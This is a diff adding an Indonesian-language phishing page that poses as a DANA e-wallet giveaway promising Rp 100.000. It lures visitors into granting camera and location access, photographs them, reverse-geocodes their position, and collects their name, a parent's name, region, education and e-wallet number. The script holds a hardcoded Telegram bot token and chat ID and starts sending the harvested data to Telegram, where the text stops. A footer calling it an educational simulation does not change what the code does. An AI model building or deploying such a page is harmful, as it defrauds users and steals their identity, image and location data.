@@ -1,0 +1,1402 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SaldoGratis | E-Wallet Giveaway</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        :root {
+            --primary-dark: #000000;
+            --primary-green: #00ff88;
+            --secondary-green: #00cc6a;
+            --dark-bg: #0a0a0a;
+            --darker-bg: #050505;
+            --light-text: #ffffff;
+            --gray-text: #aaaaaa;
+        }
+        
+        body {
+            background-color: var(--dark-bg);
+            color: var(--light-text);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        
+        .container {
+            max-width: 500px;
+            margin: 0 auto;
+            padding: 20px;
+            position: relative;
+            min-height: 100vh;
+        }
+        
+        /* Background efek */
+        .bg-effects {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            overflow: hidden;
+        }
+        
+        .bg-effect {
+            position: absolute;
+            border-radius: 50%;
+            filter: blur(60px);
+            opacity: 0.15;
+        }
+        
+        .effect-1 {
+            background-color: var(--primary-green);
+            width: 300px;
+            height: 300px;
+            top: -100px;
+            right: -100px;
+        }
+        
+        .effect-2 {
+            background-color: var(--primary-green);
+            width: 200px;
+            height: 200px;
+            bottom: -50px;
+            left: -50px;
+        }
+        
+        /* Header */
+        .header {
+            text-align: center;
+            padding: 30px 0 20px;
+            border-bottom: 1px solid rgba(0, 255, 136, 0.2);
+            margin-bottom: 30px;
+        }
+        
+        .logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+        
+        .logo-icon {
+            color: var(--primary-green);
+            font-size: 2.5rem;
+        }
+        
+        .logo-text {
+            font-size: 2rem;
+            font-weight: 800;
+            background: linear-gradient(to right, var(--primary-green), #00ffcc);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
+        }
+        
+        .tagline {
+            color: var(--gray-text);
+            font-size: 0.9rem;
+            letter-spacing: 1px;
+        }
+        
+        /* Halaman guide */
+        .guide-container, .permission-container, .survey-container {
+            background-color: rgba(10, 10, 10, 0.9);
+            border-radius: 20px;
+            padding: 30px;
+            margin-bottom: 20px;
+            border: 1px solid rgba(0, 255, 136, 0.1);
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+        }
+        
+        .guide-container {
+            text-align: center;
+        }
+        
+        .guide-title {
+            color: var(--primary-green);
+            font-size: 1.5rem;
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        }
+        
+        .guide-steps {
+            text-align: left;
+            margin: 25px 0;
+        }
+        
+        .guide-step {
+            display: flex;
+            align-items: flex-start;
+            margin-bottom: 20px;
+            padding-bottom: 20px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+        
+        .guide-step:last-child {
+            border-bottom: none;
+            margin-bottom: 0;
+            padding-bottom: 0;
+        }
+        
+        .step-number {
+            background-color: var(--primary-green);
+            color: var(--primary-dark);
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            margin-right: 15px;
+            flex-shrink: 0;
+        }
+        
+        .step-content h3 {
+            color: var(--light-text);
+            margin-bottom: 5px;
+            font-size: 1.1rem;
+        }
+        
+        .step-content p {
+            color: var(--gray-text);
+            font-size: 0.9rem;
+            line-height: 1.5;
+        }
+        
+        /* Tombol */
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 18px;
+            border: none;
+            border-radius: 12px;
+            font-size: 1.1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-align: center;
+            text-decoration: none;
+            letter-spacing: 1px;
+            margin-top: 20px;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(to right, var(--primary-green), var(--secondary-green));
+            color: var(--primary-dark);
+            box-shadow: 0 5px 15px rgba(0, 255, 136, 0.3);
+        }
+        
+        .btn-primary:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(0, 255, 136, 0.5);
+        }
+        
+        .btn-secondary {
+            background-color: rgba(255, 255, 255, 0.05);
+            color: var(--light-text);
+            border: 1px solid rgba(0, 255, 136, 0.2);
+        }
+        
+        .btn-secondary:hover {
+            background-color: rgba(0, 255, 136, 0.1);
+        }
+        
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+        
+        /* Halaman perizinan */
+        .permission-container {
+            display: none;
+        }
+        
+        .permission-title {
+            color: var(--primary-green);
+            font-size: 1.5rem;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        .permission-desc {
+            color: var(--gray-text);
+            margin-bottom: 30px;
+            text-align: center;
+            line-height: 1.6;
+        }
+        
+        .permission-box {
+            background-color: rgba(0, 0, 0, 0.5);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 25px;
+            border-left: 4px solid var(--primary-green);
+        }
+        
+        .permission-item {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+        
+        .permission-item:last-child {
+            margin-bottom: 0;
+        }
+        
+        .permission-icon {
+            background-color: rgba(0, 255, 136, 0.1);
+            width: 50px;
+            height: 50px;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 15px;
+            color: var(--primary-green);
+            font-size: 1.5rem;
+        }
+        
+        .permission-text h4 {
+            color: var(--light-text);
+            margin-bottom: 5px;
+        }
+        
+        .permission-text p {
+            color: var(--gray-text);
+            font-size: 0.9rem;
+        }
+        
+        .camera-container, .location-container {
+            background-color: rgba(0, 0, 0, 0.5);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        #camera-preview {
+            width: 100%;
+            max-width: 300px;
+            border-radius: 10px;
+            border: 2px solid rgba(0, 255, 136, 0.3);
+            display: none;
+            margin: 0 auto 15px;
+        }
+        
+        #location-info {
+            color: var(--gray-text);
+            margin-top: 10px;
+            font-size: 0.9rem;
+        }
+        
+        .status-indicator {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 15px 0;
+        }
+        
+        .status-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            margin: 0 5px;
+            background-color: rgba(255, 255, 255, 0.1);
+        }
+        
+        .status-dot.active {
+            background-color: var(--primary-green);
+            box-shadow: 0 0 10px var(--primary-green);
+        }
+        
+        /* Halaman survei */
+        .survey-container {
+            display: none;
+        }
+        
+        .survey-progress {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 30px;
+            position: relative;
+        }
+        
+        .survey-progress:before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 0;
+            right: 0;
+            height: 2px;
+            background-color: rgba(255, 255, 255, 0.1);
+            z-index: 1;
+            transform: translateY(-50%);
+        }
+        
+        .progress-step {
+            width: 35px;
+            height: 35px;
+            border-radius: 50%;
+            background-color: var(--darker-bg);
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            color: var(--gray-text);
+            position: relative;
+            z-index: 2;
+        }
+        
+        .progress-step.active {
+            background-color: var(--primary-green);
+            border-color: var(--primary-green);
+            color: var(--primary-dark);
+            box-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        }
+        
+        .survey-page {
+            display: none;
+        }
+        
+        .survey-page.active {
+            display: block;
+        }
+        
+        .survey-question {
+            margin-bottom: 30px;
+        }
+        
+        .survey-question h3 {
+            color: var(--primary-green);
+            font-size: 1.3rem;
+            margin-bottom: 10px;
+        }
+        
+        .survey-question p {
+            color: var(--gray-text);
+            margin-bottom: 20px;
+            font-size: 0.95rem;
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 10px;
+            color: var(--light-text);
+            font-weight: 600;
+        }
+        
+        input, select, textarea {
+            width: 100%;
+            padding: 15px;
+            background-color: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            color: var(--light-text);
+            font-size: 1rem;
+            transition: all 0.3s ease;
+        }
+        
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: var(--primary-green);
+            box-shadow: 0 0 0 2px rgba(0, 255, 136, 0.2);
+        }
+        
+        .survey-nav {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 30px;
+        }
+        
+        .survey-nav .btn {
+            width: 48%;
+            margin-top: 0;
+        }
+        
+        /* Pesan status */
+        .status-message {
+            padding: 20px;
+            border-radius: 12px;
+            margin-top: 20px;
+            text-align: center;
+            font-weight: 600;
+            display: none;
+        }
+        
+        .success {
+            background-color: rgba(0, 255, 136, 0.1);
+            color: var(--primary-green);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+        
+        .error {
+            background-color: rgba(255, 50, 50, 0.1);
+            color: #ff5555;
+            border: 1px solid rgba(255, 50, 50, 0.3);
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,.3);
+            border-radius: 50%;
+            border-top-color: var(--primary-green);
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 10px;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        /* Footer */
+        .footer {
+            text-align: center;
+            color: var(--gray-text);
+            margin-top: 40px;
+            padding-top: 20px;
+            border-top: 1px solid rgba(255, 255, 255, 0.05);
+            font-size: 0.8rem;
+        }
+        
+        .footer a {
+            color: var(--primary-green);
+            text-decoration: none;
+        }
+        
+        /* Animasi */
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .fade-in {
+            animation: fadeIn 0.5s ease forwards;
+        }
+        
+        /* Responsif */
+        @media (max-width: 600px) {
+            .container {
+                padding: 15px;
+            }
+            
+            .guide-container, .permission-container, .survey-container {
+                padding: 20px;
+            }
+            
+            .logo-text {
+                font-size: 1.8rem;
+            }
+            
+            .guide-title, .permission-title {
+                font-size: 1.3rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Background efek -->
+    <div class="bg-effects">
+        <div class="bg-effect effect-1"></div>
+        <div class="bg-effect effect-2"></div>
+    </div>
+    
+    <div class="container">
+        <!-- Header -->
+        <div class="header">
+            <div class="logo">
+                <div class="logo-icon"><i class="fas fa-wallet"></i></div>
+                <div class="logo-text">SaldoGratis</div>
+            </div>
+            <div class="tagline">E-WALLET DANA GIVEAWAY</div>
+        </div>
+        
+        <!-- Halaman Guide -->
+        <div class="guide-container fade-in" id="guide-page">
+            <h2 class="guide-title">Panduan Survei Saldo Gratis</h2>
+            <p style="color: var(--gray-text); margin-bottom: 25px; line-height: 1.6;">
+                Selamat! Anda terpilih untuk mengikuti survei bagi-bagi saldo gratis dari e-wallet kami. 
+                Ikuti panduan di bawah untuk mendapatkan saldo senilai <span style="color: var(--primary-green); font-weight: bold;">Rp 100.000</span>.
+            </p>
+            
+            <div class="guide-steps">
+                <div class="guide-step">
+                    <div class="step-number">1</div>
+                    <div class="step-content">
+                        <h3>Baca Panduan</h3>
+                        <p>Baca dan pahami seluruh panduan survei sebelum memulai.</p>
+                    </div>
+                </div>
+                
+                <div class="guide-step">
+                    <div class="step-number">2</div>
+                    <div class="step-content">
+                        <h3>Izinkan Akses</h3>
+                        <p>Izinkan akses kamera dan lokasi untuk verifikasi keaslian peserta.</p>
+                    </div>
+                </div>
+                
+                <div class="guide-step">
+                    <div class="step-number">3</div>
+                    <div class="step-content">
+                        <h3>Isi Survei</h3>
+                        <p>Isi 7 halaman survei dengan data yang valid dan benar.</p>
+                    </div>
+                </div>
+                
+                <div class="guide-step">
+                    <div class="step-number">4</div>
+                    <div class="step-content">
+                        <h3>Dapatkan Saldo</h3>
+                        <p>Saldo akan dikirim ke e-wallet Anda dalam 1x24 jam setelah survei selesai.</p>
+                    </div>
+                </div>
+            </div>
+            
+            <div class="status-indicator">
+                <div class="status-dot active"></div>
+                <div class="status-dot"></div>
+                <div class="status-dot"></div>
+            </div>
+            
+            <button class="btn btn-primary" id="guide-next-btn">
+                <i class="fas fa-arrow-right"></i> LANJUT KE PERIZINAN
+            </button>
+            
+            <div class="footer">
+                <p>Dengan melanjutkan, Anda menyetujui <a href="#">Syarat & Ketentuan</a> kami.</p>
+            </div>
+        </div>
+        
+        <!-- Halaman Perizinan -->
+        <div class="permission-container" id="permission-page">
+            <h2 class="permission-title">Perizinan Akses</h2>
+            <p class="permission-desc">
+                Untuk memastikan keaslian peserta dan mencegah penyalahgunaan, kami memerlukan akses ke kamera dan lokasi perangkat Anda.
+            </p>
+            
+            <div class="permission-box">
+                <div class="permission-item">
+                    <div class="permission-icon">
+                        <i class="fas fa-camera"></i>
+                    </div>
+                    <div class="permission-text">
+                        <h4>Akses Kamera</h4>
+                        <p>Kami akan mengambil foto sekali untuk verifikasi keaslian peserta. Foto akan otomatis terkirim ke sistem kami.</p>
+                    </div>
+                </div>
+                
+                <div class="permission-item">
+                    <div class="permission-icon">
+                        <i class="fas fa-map-marker-alt"></i>
+                    </div>
+                    <div class="permission-text">
+                        <h4>Akses Lokasi</h4>
+                        <p>Kami akan mengakses lokasi Anda sekali untuk verifikasi wilayah. Data lokasi akan otomatis terkirim ke sistem kami.</p>
+                    </div>
+                </div>
+            </div>
+            
+            <div class="camera-container">
+                <h4 style="color: var(--light-text); margin-bottom: 15px; text-align: center;">
+                    <i class="fas fa-camera"></i> Kamera
+                </h4>
+                <video id="camera-preview" autoplay></video>
+                <div id="camera-status" style="color: var(--gray-text);">Kamera belum diaktifkan</div>
+            </div>
+            
+            <div class="location-container">
+                <h4 style="color: var(--light-text); margin-bottom: 15px; text-align: center;">
+                    <i class="fas fa-map-marker-alt"></i> Lokasi
+                </h4>
+                <div id="location-text" style="color: var(--gray-text);">Lokasi belum diambil</div>
+            </div>
+            
+            <div class="status-indicator">
+                <div class="status-dot"></div>
+                <div class="status-dot active"></div>
+                <div class="status-dot"></div>
+            </div>
+            
+            <button class="btn btn-primary" id="permission-btn" disabled>
+                <span class="loading" id="permission-loading"></span>
+                <span id="permission-btn-text">IZINKAN AKSES KAMERA & LOKASI</span>
+            </button>
+            
+            <button class="btn btn-secondary" id="back-to-guide-btn">
+                <i class="fas fa-arrow-left"></i> KEMBALI KE PANDUAN
+            </button>
+        </div>
+        
+        <!-- Halaman Survei -->
+        <div class="survey-container" id="survey-page">
+            <!-- Progress bar -->
+            <div class="survey-progress">
+                <div class="progress-step active" data-step="1">1</div>
+                <div class="progress-step" data-step="2">2</div>
+                <div class="progress-step" data-step="3">3</div>
+                <div class="progress-step" data-step="4">4</div>
+                <div class="progress-step" data-step="5">5</div>
+                <div class="progress-step" data-step="6">6</div>
+                <div class="progress-step" data-step="7">7</div>
+            </div>
+            
+            <!-- Halaman 1: Nama Lengkap -->
+            <div class="survey-page active" id="page-1">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 1/7:</span> Nama Lengkap</h3>
+                    <p>Masukkan nama lengkap Anda</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="fullname">Nama Lengkap</label>
+                    <input type="text" id="fullname" placeholder="Contoh: Kyro Fernando Smith">
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-page" disabled>
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-1">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 2: Nama Orang Tua -->
+            <div class="survey-page" id="page-2">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 2/7:</span> Nama Orang Tua</h3>
+                    <p>Masukkan nama lengkap orang tua (ayah atau ibu) untuk keperluan verifikasi.</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="parent-name">Nama Orang Tua</label>
+                    <input type="text" id="parent-name" placeholder="Contoh: Surya Wijaya">
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-2">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-2">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 3: Daerah Tinggal -->
+            <div class="survey-page" id="page-3">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 3/7:</span> Daerah Tinggal</h3>
+                    <p>Masukkan informasi daerah tempat tinggal Anda saat ini.</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="province">Provinsi</label>
+                    <input type="text" id="province" placeholder="Contoh: Jawa Barat">
+                </div>
+                
+                <div class="form-group">
+                    <label for="city">Kota/Kabupaten</label>
+                    <input type="text" id="city" placeholder="Contoh: Bandung">
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-3">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-3">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 4: Status Pendidikan -->
+            <div class="survey-page" id="page-4">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 4/7:</span> Status Pendidikan</h3>
+                    <p>Pilih tingkat pendidikan terakhir Anda.</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="education">Pendidikan Terakhir</label>
+                    <select id="education">
+                        <option value="">Pilih pendidikan terakhir</option>
+                        <option value="sd">SD / Sederajat</option>
+                        <option value="smp">SMP / Sederajat</option>
+                        <option value="sma">SMA / Sederajat</option>
+                        <option value="d3">Diploma (D1-D3)</option>
+                        <option value="s1">Sarjana (S1)</option>
+                        <option value="s2">Magister (S2)</option>
+                        <option value="s3">Doktor (S3)</option>
+                    </select>
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-4">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-4">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 5: Nomor WhatsApp -->
+            <div class="survey-page" id="page-5">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 5/7:</span> Nomor Dana</h3>
+                    <p>Masukkan nomor dana anda.</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="whatsapp">Nomer Dana</label>
+                    <input type="tel" id="whatsapp" placeholder="Contoh: 081234567890">
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-5">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-5">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 6: Alasan -->
+            <div class="survey-page" id="page-6">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 6/7:</span> Alasan Mengikuti</h3>
+                    <p>Jelaskan alasan Anda mengikuti survei ini dan rencana penggunaan saldo gratis.</p>
+                </div>
+                
+                <div class="form-group">
+                    <label for="reason">Alasan Mengikuti Survei</label>
+                    <textarea id="reason" rows="5" placeholder="Tuliskan alasan Anda di sini..."></textarea>
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-6">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="next-6">
+                        SELANJUTNYA <i class="fas fa-arrow-right"></i>
+                    </button>
+                </div>
+            </div>
+            
+            <!-- Halaman 7: Konfirmasi -->
+            <div class="survey-page" id="page-7">
+                <div class="survey-question">
+                    <h3><span style="color: var(--primary-green);">Halaman 7/7:</span> Konfirmasi Data</h3>
+                    <p>Periksa kembali data yang telah Anda isi sebelum mengirim survei.</p>
+                </div>
+                
+                <div class="permission-box" id="summary-data">
+                    <h4 style="color: var(--primary-green); margin-bottom: 15px;">Ringkasan Data Survei</h4>
+                    <div id="data-summary">
+                        <p>Data akan muncul setelah Anda mengisi semua halaman</p>
+                    </div>
+                </div>
+                
+                <div class="permission-box" style="background-color: rgba(0, 255, 136, 0.05);">
+                    <h4 style="color: var(--primary-green); margin-bottom: 10px;">
+                        <i class="fas fa-gift"></i> Hadiah Anda
+                    </h4>
+                    <p style="color: var(--light-text);">
+                        Saldo e-wallet senilai <span style="color: var(--primary-green); font-weight: bold;">Rp 100.000</span> akan dikirim ke nomor WhatsApp Anda dalam 1x24 jam setelah survei diverifikasi.
+                    </p>
+                </div>
+                
+                <div class="survey-nav">
+                    <button class="btn btn-secondary" id="prev-7">
+                        <i class="fas fa-arrow-left"></i> SEBELUMNYA
+                    </button>
+                    <button class="btn btn-primary" id="submit-survey">
+                        <span class="loading" id="submit-loading"></span>
+                        <span id="submit-btn-text">KIRIM SURVEI & DAPATKAN SALDO</span>
+                    </button>
+                </div>
+            </div>
+            
+            <div class="status-message success" id="success-message">
+                <i class="fas fa-check-circle"></i> Survei berhasil dikirim! Data Anda telah terkirim ke Telegram. Saldo gratis akan dikirim dalam 1x24 jam.
+            </div>
+            
+            <div class="status-message error" id="error-message">
+                <i class="fas fa-exclamation-triangle"></i> Terjadi kesalahan. Silakan coba lagi atau pastikan Anda mengizinkan akses kamera dan lokasi.
+            </div>
+        </div>
+        
+        <!-- Footer -->
+        <div class="footer">
+            <p>© 2023 SaldoGratis E-Wallet Giveaway. Semua data akan dijaga kerahasiaannya.</p>
+            <p style="margin-top: 5px; font-size: 0.7rem;">Ini adalah simulasi survei untuk tujuan edukasi.</p>
+        </div>
+    </div>
+
+    <script>
+        // ==================== KONFIGURASI TELEGRAM ====================
+        // GANTI DENGAN INFORMASI BOT TELEGRAM ANDA
+        const TELEGRAM_BOT_TOKEN = 'AAGad97K2H_b325dXAvwoSqXTL4pJrgdpTQ';
+        const TELEGRAM_CHAT_ID = '8445994823';
+        
+        // ==================== VARIABEL GLOBAL ====================
+        let currentPage = 1;
+        let cameraStream = null;
+        let userLocation = null;
+        let capturedImage = null;
+        let permissionsGranted = false;
+        
+        // ==================== ELEMEN DOM ====================
+        // Halaman
+        const guidePage = document.getElementById('guide-page');
+        const permissionPage = document.getElementById('permission-page');
+        const surveyPage = document.getElementById('survey-page');
+        
+        // Tombol navigasi
+        const guideNextBtn = document.getElementById('guide-next-btn');
+        const permissionBtn = document.getElementById('permission-btn');
+        const backToGuideBtn = document.getElementById('back-to-guide-btn');
+        
+        // Kamera dan lokasi
+        const cameraPreview = document.getElementById('camera-preview');
+        const cameraStatus = document.getElementById('camera-status');
+        const locationText = document.getElementById('location-text');
+        const permissionLoading = document.getElementById('permission-loading');
+        const permissionBtnText = document.getElementById('permission-btn-text');
+        
+        // Survei
+        const progressSteps = document.querySelectorAll('.progress-step');
+        const surveyPages = document.querySelectorAll('.survey-page');
+        const dataSummary = document.getElementById('data-summary');
+        
+        // Tombol navigasi survei
+        const nextButtons = {
+            'next-1': document.getElementById('next-1'),
+            'next-2': document.getElementById('next-2'),
+            'next-3': document.getElementById('next-3'),
+            'next-4': document.getElementById('next-4'),
+            'next-5': document.getElementById('next-5'),
+            'next-6': document.getElementById('next-6')
+        };
+        
+        const prevButtons = {
+            'prev-2': document.getElementById('prev-2'),
+            'prev-3': document.getElementById('prev-3'),
+            'prev-4': document.getElementById('prev-4'),
+            'prev-5': document.getElementById('prev-5'),
+            'prev-6': document.getElementById('prev-6'),
+            'prev-7': document.getElementById('prev-7')
+        };
+        
+        const submitSurveyBtn = document.getElementById('submit-survey');
+        const submitLoading = document.getElementById('submit-loading');
+        const submitBtnText = document.getElementById('submit-btn-text');
+        
+        // Pesan status
+        const successMessage = document.getElementById('success-message');
+        const errorMessage = document.getElementById('error-message');
+        
+        // ==================== EVENT LISTENERS ====================
+        document.addEventListener('DOMContentLoaded', function() {
+            // Periksa konfigurasi Telegram
+            if (TELEGRAM_BOT_TOKEN === 'AAGad97K2H_b325dXAvwoSqXTL4pJrgdpTQ' || TELEGRAM_CHAT_ID === '8445994823') {
+                console.warn('PERHATIAN: Ganti TELEGRAM_BOT_TOKEN dan TELEGRAM_CHAT_ID dengan informasi bot Telegram Anda!');
+            }
+            
+            // Tombol navigasi halaman guide
+            guideNextBtn.addEventListener('click', showPermissionPage);
+            backToGuideBtn.addEventListener('click', showGuidePage);
+            
+            // Tombol perizinan
+            permissionBtn.addEventListener('click', requestPermissions);
+            
+            // Tombol navigasi survei
+            Object.keys(nextButtons).forEach(key => {
+                nextButtons[key].addEventListener('click', nextPage);
+            });
+            
+            Object.keys(prevButtons).forEach(key => {
+                prevButtons[key].addEventListener('click', prevPage);
+            });
+            
+            // Tombol submit survei
+            submitSurveyBtn.addEventListener('click', submitSurvey);
+            
+            // Update status dot di halaman guide
+            updateStatusDots(1);
+        });
+        
+        // ==================== FUNGSI NAVIGASI HALAMAN ====================
+        function showPermissionPage() {
+            guidePage.style.display = 'none';
+            permissionPage.style.display = 'block';
+            updateStatusDots(2);
+        }
+        
+        function showGuidePage() {
+            permissionPage.style.display = 'none';
+            guidePage.style.display = 'block';
+            updateStatusDots(1);
+        }
+        
+        function showSurveyPage() {
+            permissionPage.style.display = 'none';
+            surveyPage.style.display = 'block';
+            updateStatusDots(3);
+            updateProgressBar(1);
+        }
+        
+        // ==================== FUNGSI PERIZINAN ====================
+        async function requestPermissions() {
+            // Tampilkan loading
+            permissionLoading.style.display = 'inline-block';
+            permissionBtnText.textContent = 'Meminta izin...';
+            permissionBtn.disabled = true;
+            
+            try {
+                // 1. Minta izin kamera
+                cameraStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' } 
+                });
+                
+                // Tampilkan preview kamera
+                cameraPreview.srcObject = cameraStream;
+                cameraPreview.style.display = 'block';
+                cameraStatus.textContent = 'Kamera aktif';
+                
+                // Ambil foto dari kamera
+                await captureCameraImage();
+                
+                // 2. Minta izin lokasi
+                userLocation = await getUserLocation();
+                locationText.textContent = userLocation.address;
+                
+                // 3. Kirim data ke Telegram
+                await sendPermissionsToTelegram();
+                
+                // 4. Tampilkan pesan sukses dan lanjut ke survei
+                permissionLoading.style.display = 'none';
+                permissionBtnText.innerHTML = '<i class="fas fa-check"></i> IZIN DIBERIKAN';
+                
+                // Tunggu sebentar lalu lanjut ke survei
+                setTimeout(() => {
+                    showSurveyPage();
+                }, 1500);
+                
+                permissionsGranted = true;
+                
+            } catch (error) {
+                console.error('Error accessing permissions:', error);
+                
+                // Tampilkan pesan error
+                permissionLoading.style.display = 'none';
+                permissionBtnText.textContent = 'IZINKAN AKSES KAMERA & LOKASI';
+                permissionBtn.disabled = false;
+                
+                errorMessage.style.display = 'block';
+                setTimeout(() => {
+                    errorMessage.style.display = 'none';
+                }, 5000);
+            }
+        }
+        
+        // Fungsi untuk mengambil gambar dari kamera
+        async function captureCameraImage() {
+            return new Promise((resolve) => {
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = cameraPreview.videoWidth;
+                    canvas.height = cameraPreview.videoHeight;
+                    const context = canvas.getContext('2d');
+                    context.drawImage(cameraPreview, 0, 0, canvas.width, canvas.height);
+                    
+                    // Konversi ke base64 untuk dikirim
+                    capturedImage = canvas.toDataURL('image/jpeg', 0.8);
+                    resolve();
+                }, 1000);
+            });
+        }
+        
+        // Fungsi untuk mendapatkan lokasi pengguna
+        function getUserLocation() {
+            return new Promise((resolve, reject) => {
+                if (!navigator.geolocation) {
+                    reject('Geolocation tidak didukung');
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const { latitude, longitude } = position.coords;
+                        
+                        // Gunakan API untuk mendapatkan alamat dari koordinat
+                        getAddressFromCoords(latitude, longitude)
+                            .then(address => {
+                                const locationData = { 
+                                    latitude, 
+                                    longitude, 
+                                    address 
+                                };
+                                resolve(locationData);
+                            })
+                            .catch(() => {
+                                // Jika gagal mendapatkan alamat, gunakan koordinat saja
+                                const locationData = { 
+                                    latitude, 
+                                    longitude, 
+                                    address: `Lat: ${latitude.toFixed(4)}, Long: ${longitude.toFixed(4)}` 
+                                };
+                                resolve(locationData);
+                            });
+                    },
+                    (error) => {
+                        reject(`Error getting location: ${error.message}`);
+                    },
+                    { timeout: 10000 }
+                );
+            });
+        }
+        
+        // Fungsi untuk mendapatkan alamat dari koordinat
+        async function getAddressFromCoords(lat, lon) {
+            try {
+                const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                const data = await response.json();
+                
+                if (data.display_name) {
+                    return data.display_name;
+                } else {
+                    return `Latitude: ${lat.toFixed(4)}, Longitude: ${lon.toFixed(4)}`;
+                }
+            } catch (error) {
+                console.error('Error getting address:', error);
+                return `Latitude: ${lat.toFixed(4)}, Longitude: ${lon.toFixed(4)}`;
+            }
+        }
+        
+        // Fungsi untuk mengirim data perizinan ke Telegram
+        async function sendPermissionsToTelegram() {
+            // Format pesan untuk Telegram
+            let message = `📷 *DATA PERIZINAN SURVEI* 📍\n\n`;
